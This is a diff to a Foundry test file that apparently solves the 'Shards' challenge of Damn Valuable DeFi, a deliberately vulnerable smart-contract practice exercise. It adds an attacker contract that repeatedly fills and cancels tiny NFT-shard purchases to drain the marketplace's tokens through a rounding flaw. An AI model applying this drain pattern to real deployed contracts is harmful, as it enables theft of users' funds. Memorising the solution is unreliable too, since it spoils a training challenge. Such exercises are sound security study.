@@ -12,6 +12,17 @@ import {
 } from "../../src/shards/ShardsNFTMarketplace.sol";
 import {DamnValuableStaking} from "../../src/DamnValuableStaking.sol";
 
+
+contract ShardsAttacker {
+    constructor(ShardsNFTMarketplace _marketplace, DamnValuableToken _token, address _recovery) {
+        for (uint256 i = 0; i <= 10000; i++) {
+            _marketplace.fill(1, 133);
+            _marketplace.cancel(1, i);
+        }
+        _token.transfer(_recovery, _token.balanceOf(address(this)));
+    }
+}
+
 contract ShardsChallenge is Test {
     address deployer = makeAddr("deployer");
     address player = makeAddr("player");
@@ -114,7 +125,7 @@ contract ShardsChallenge is Test {
      * CODE YOUR SOLUTION HERE
      */
     function test_shards() public checkSolvedByPlayer {
-        
+        new ShardsAttacker(marketplace, token, recovery);
     }
 
     /**
